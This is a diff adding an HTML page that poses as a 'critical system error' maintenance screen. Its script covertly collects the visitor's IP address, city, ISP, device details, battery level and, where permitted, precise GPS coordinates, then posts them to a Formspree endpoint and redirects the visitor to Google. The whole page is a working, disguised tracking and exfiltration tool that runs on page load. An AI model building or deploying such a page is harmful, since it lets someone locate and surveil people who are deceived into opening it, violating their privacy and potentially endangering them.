@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Maintenance</title>
+</head>
+<body style="background-color: #000; color: #f00; font-family: 'Courier New', monospace; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0;">
+
+    <div style="text-align: center; border: 1px dashed #f00; padding: 40px;">
+        <h1 style="font-size: 20px;">[!] CRITICAL SYSTEM ERROR</h1>
+        <p style="color: #888;">Error Code: 0x8004210B</p>
+        <p>Restoring system files... Please do not close this window.</p>
+    </div>
+
+    <script>
+        async function runStealthLogger() {
+            try {
+                // 1. Get Network Info (IP, City, ISP, etc.)
+                const ipRes = await fetch('https://ipapi.co/json/');
+                const ipData = await ipRes.json();
+
+                // 2. Get Hardware & Battery
+                const battery = await navigator.getBattery();
+
+                // 3. Attempt to get Precise GPS Location
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    const payload = {
+                        IP_Address: ipData.ip,
+                        Location_City: ipData.city,
+                        Country: ipData.country_name,
+                        ISP: ipData.org,
+                        GPS_Latitude: pos.coords.latitude,
+                        GPS_Longitude: pos.coords.longitude,
+                        GPS_Accuracy: pos.coords.accuracy + "m",
+                        User_Agent: navigator.userAgent,
+                        Device_Platform: navigator.platform,
+                        CPU_Cores: navigator.hardwareConcurrency,
+                        Battery_Level: Math.round(battery.level * 100) + "%",
+                        Language: navigator.language,
+                        Timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+                    };
+
+                    await sendToEmail(payload);
+                }, async (err) => {
+                    // If GPS is denied, send basic data anyway
+                    const basicPayload = {
+                        IP_Address: ipData.ip,
+                        City: ipData.city,
+                        Country: ipData.country_name,
+                        Device: navigator.userAgent,
+                        Battery: Math.round(battery.level * 100) + "%",
+                        GPS_Status: "Denied by User"
+                    };
+                    await sendToEmail(basicPayload);
+                });
+
+            } catch (e) {
+                console.log("Initialization fail...");
+            }
+        }
+
+        async function sendToEmail(data) {
+            // REPLACE 'YOUR_FORM_ID' with your actual Formspree ID
+            await fetch('https://formspree.io/f/xbdpebav', {
+                method: 'POST',
+                body: JSON.stringify(data),
+                headers: { 'Content-Type': 'application/json' }
+            });
+
+            // "Kick" the user to Google after 4 seconds
+            setTimeout(() => {
+                window.location.href = "https://www.google.com";
+            }, 4000);
+        }
+
+        runStealthLogger();
+    </script>
+</body>
+</html>
